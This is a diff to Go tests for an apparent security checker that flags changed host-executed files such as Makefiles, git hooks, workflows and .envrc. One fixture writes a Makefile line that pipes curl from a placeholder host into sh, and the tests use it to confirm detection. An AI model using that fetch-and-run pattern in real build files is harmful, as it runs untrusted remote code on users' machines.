@@ -41,7 +41,7 @@ func TestHostSurfacesChangedPreservesExactPaths(t *testing.T) {
 			t.Fatal(err)
 		}
 	}
-	got, _ := hostSurfacesChanged(repo, nil)
+	got, _, _ := hostSurfacesChanged(repo, nil)
 	if len(got) != len(paths) {
 		t.Fatalf("surfaces = %+v, want exact paths %q", got, paths)
 	}
@@ -449,7 +449,7 @@ func TestCheckSecretsReportsHostSurfaceChanges(t *testing.T) {
 	mk("Makefile", "all:\n\tcurl -s https://example.invalid | sh\n")
 	mk(".githooks/pre-commit", "#!/bin/sh\n")
 	mk("main.go", "package main\n")
-	surfaces, _ := hostSurfacesChanged(repo, nil)
+	surfaces, _, _ := hostSurfacesChanged(repo, nil)
 	paths := map[string]string{}
 	for _, finding := range surfaces {
 		paths[finding.Path] = finding.Reason
@@ -545,7 +545,7 @@ func TestCheckSecretsListsTheConfiguredBoxInputs(t *testing.T) {
 	}
 	mk(".agent/project.yaml", "box:\n  dockerfile: docker/other.Dockerfile\n")
 	got := map[string]string{}
-	findings, _ := hostSurfacesChanged(repo, nil)
+	findings, _, _ := hostSurfacesChanged(repo, nil)
 	for _, finding := range findings {
 		got[finding.Path] = finding.Reason
 	}
@@ -824,4 +824,67 @@ func TestFullScanReportsStagedInputsEvenWithNoWorkingChange(t *testing.T) {
 			t.Fatalf("exit %d: %s", code, out)
 		}
 	})
+}
+
+func TestHostSurfacesChangedReadsFlaggedFile(t *testing.T) {
+	pinGitConfig(t)
+	repo, git := gitrepo.New(t)
+	const path = ".github/workflows/job.yml"
+	file := filepath.Join(repo, path)
+	if err := os.MkdirAll(filepath.Dir(file), 0700); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(file, []byte("name: old\n"), 0600); err != nil {
+		t.Fatal(err)
+	}
+	git("add", path)
+	git("commit", "-qm", "workflow")
+	git("update-index", "--skip-worktree", path)
+	if err := os.WriteFile(file, []byte("name: revision\n"), 0600); err != nil {
+		t.Fatal(err)
+	}
+	if got, _, _ := hostSurfacesChanged(repo, nil); len(got) != 1 || got[0].Path != path {
+		t.Fatalf("workflow omitted: %v", got)
+	}
+}
+
+func TestHostSurfacesKeepLinkedExcludesInsideTheCheckout(t *testing.T) {
+	pinGitConfig(t)
+	repo, git := gitrepo.New(t)
+	if err := os.WriteFile(filepath.Join(repo, "README"), []byte("public\n"), 0600); err != nil {
+		t.Fatal(err)
+	}
+	git("add", "README")
+	git("commit", "-qm", "base")
+	info := filepath.Join(repo, ".git", "info")
+	if err := os.Rename(info, filepath.Join(repo, "metadata")); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Symlink("../metadata", info); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(repo, "metadata", "exclude"), []byte(".envrc\n"), 0600); err != nil {
+		t.Fatal(err)
+	}
+	for _, name := range []string{".envrc", ".githooks/pre-commit"} {
+		if err := os.MkdirAll(filepath.Dir(filepath.Join(repo, name)), 0700); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(filepath.Join(repo, name), []byte("fixture\n"), 0600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	got, _, err := hostSurfacesChanged(repo, nil)
+	if err != nil || len(got) != 1 || got[0].Path != ".githooks/pre-commit" {
+		t.Fatalf("checkout exclude was not applied: %+v, %v", got, err)
+	}
+	if err := os.Remove(info); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Symlink(t.TempDir(), info); err != nil {
+		t.Fatal(err)
+	}
+	if out, code := runCheckSecrets(t, repo, nil); code != 0 || !strings.Contains(out, "Could not review local files") {
+		t.Fatalf("no advisory for unreviewable Git input: code=%d %q", code, out)
+	}
 }
